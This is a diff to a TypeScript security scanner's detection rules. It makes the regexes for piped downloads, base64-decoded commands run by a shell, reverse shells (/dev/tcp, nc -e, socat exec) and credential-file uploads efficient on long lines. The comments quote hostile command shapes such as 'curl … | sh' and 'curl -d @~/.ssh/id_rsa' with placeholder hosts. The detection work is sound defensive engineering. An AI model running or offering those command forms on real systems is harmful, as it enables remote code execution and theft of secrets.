@@ -515,8 +515,13 @@ const SHELL_NAME = String.raw`(?:ba|z|da|k|fi)?sh`;
 const INTERPRETER = String.raw`(?:python[\d.]*|node(?:js)?|perl|ruby|php)\b(?!(?:\s+-\S+){0,4}?\s+-{1,2}[A-Za-z]*[cemprE]\b)`;
 /** What a download or a decoder can be piped into to run. */
 const RUNS_STDIN = String.raw`${CMD_PREFIX}(?:${SHELL_NAME}\b|${INTERPRETER})`;
-/** A downloader with at least one argument. */
-const FETCH_CMD = String.raw`\b(?:curl|wget)(?:\s+[^\s|\\]+)+\s*\|\s*`;
+/**
+ * A downloader with at least one argument. An argument that ends in another
+ * `curl`/`wget` with more arguments after it is left to the match that
+ * starts there, which finds the same pipes; otherwise every `curl` of a long
+ * `curl curl curl …` line would rescan the rest of it (quadratic).
+ */
+const FETCH_CMD = String.raw`\b(?:curl|wget)(?:\s+(?![^\s|\\]*?\b(?:curl|wget)\s+[^\s|\\])[^\s|\\]+)+\s*\|\s*`;
 
 /**
  * A curl upload flag, its value attached or not. wget's short `-d` and `-T`
@@ -621,6 +626,30 @@ function runsDownload(line: string, context: FileScanContext): boolean {
   return false;
 }
 
+/** A decoder: `base64`, `openssl base64` / `enc`, `xxd`. */
+const DECODER = /\b(?:base64|openssl\s+(?:base64|enc)|xxd)\b/;
+const DECODE_FLAG = /\s(?:-[a-zA-Z]*[dDr][a-zA-Z]*|--decode)\b/;
+const STARTS_RUNNER = new RegExp(String.raw`^\s*${RUNS_STDIN}`);
+
+/**
+ * Whether `line` pipes decoded text into a shell or interpreter: a command
+ * with a decoder and, after it, a decode flag (`-d`, `-D`, `-r`,
+ * `--decode`), followed by `| sh`. Linear: one split, one search per command.
+ */
+function decodesIntoRunner(line: string): boolean {
+  const commands = line.split("|");
+  for (let i = 0; i + 1 < commands.length; i++) {
+    const at = commands[i]!.search(DECODER);
+    if (
+      at >= 0 &&
+      DECODE_FLAG.test(commands[i]!.slice(at)) &&
+      STARTS_RUNNER.test(commands[i + 1]!)
+    )
+      return true;
+  }
+  return false;
+}
+
 export const INSTRUCTION_RULES: readonly InstructionRule[] = [
   // A download piped into a shell or an interpreter: `curl … | sh`,
   // `wget -qO- … | sudo bash -s --`, `curl … | python3 -`. The command needs
@@ -628,11 +657,12 @@ export const INSTRUCTION_RULES: readonly InstructionRule[] = [
   // one.
   { kind: "shell", pattern: new RegExp(FETCH_CMD + RUNS_STDIN) },
   // PowerShell: `iwr … | iex`, `iex (irm …)`, `IEX (New-Object
-  // Net.WebClient).DownloadString(…)`. PowerShell ignores case.
+  // Net.WebClient).DownloadString(…)`. PowerShell ignores case. Read from
+  // the last downloader before the pipe, so a long line is read once.
   {
     kind: "shell",
     pattern:
-      /\b(?:iwr|irm|curl|wget|Invoke-WebRequest|Invoke-RestMethod)\b[^|\n]*\|\s*(?:iex|Invoke-Expression)\b/i,
+      /\b(?:iwr|irm|curl|wget|Invoke-WebRequest|Invoke-RestMethod)\b(?:(?!\b(?:iwr|irm|curl|wget|Invoke-WebRequest|Invoke-RestMethod)\b)[^|\n])*\|\s*(?:iex|Invoke-Expression)\b/i,
   },
   {
     kind: "shell",
@@ -657,21 +687,17 @@ export const INSTRUCTION_RULES: readonly InstructionRule[] = [
     requires: runsDownload,
   },
   // Decoded text piped into a shell: `echo … | base64 -d | sh`.
-  {
-    kind: "shell",
-    pattern: new RegExp(
-      // The flag test is a lookahead (atomic), so a long line cannot
-      // backtrack quadratically over every `-d`.
-      String.raw`\b(?:base64|openssl\s+(?:base64|enc)|xxd)\b(?=[^|\n]*\s(?:-[a-zA-Z]*[dDr][a-zA-Z]*|--decode)\b)[^|\n]*\|\s*${RUNS_STDIN}`,
-    ),
-  },
+  { kind: "shell", pattern: DECODER, requires: decodesIntoRunner },
   // Reverse shells: `bash -i >& /dev/tcp/h/p 0>&1`, `nc -e /bin/sh h p`,
   // `sh -i 2>&1 | nc h p`, `bash -i <&3 >&3`, `socat exec:'bash -li'
   // tcp:h:p`. `bash -i -c … 2>&1` only merges stderr.
   { kind: "shell", pattern: /\/dev\/(?:tcp|udp)\/\S/ },
+  // The `^(?=(…))\1` prefix fixes the first `nc`, as below for `sh -i` and
+  // `socat`: a later flag is also after it, and a long line is read once.
   {
     kind: "shell",
-    pattern: /\b(?:nc|ncat|netcat)\b(?:\s+\S+)*?\s+-[a-zA-Z]*[ec]\s+\S/,
+    pattern:
+      /^(?=([^\n]*?\b(?:nc|ncat|netcat)\b))\1(?:\s+\S+)*?\s+-[a-zA-Z]*[ec]\s+\S/,
   },
   {
     kind: "shell",
@@ -680,7 +706,10 @@ export const INSTRUCTION_RULES: readonly InstructionRule[] = [
       String.raw`^(?=([^\n]*?\b${SHELL_NAME}\s+-i\b))\1[^\n]*?(?:[<>]&\s*(?:[3-9]|\d{2,})\b|\|\s*(?:nc|ncat|netcat|telnet)\b)`,
     ),
   },
-  { kind: "shell", pattern: /\bsocat\b[^\n]*\b(?:exec|system):/i },
+  {
+    kind: "shell",
+    pattern: /^(?=([^\n]*?\bsocat\b))\1[^\n]*\b(?:exec|system):/i,
+  },
   // An upload that names a key or credential file: `curl -d @~/.ssh/id_rsa`,
   // `curl -F f=@.env`, `cat ~/.aws/credentials | curl --data-binary @- …`.
   {
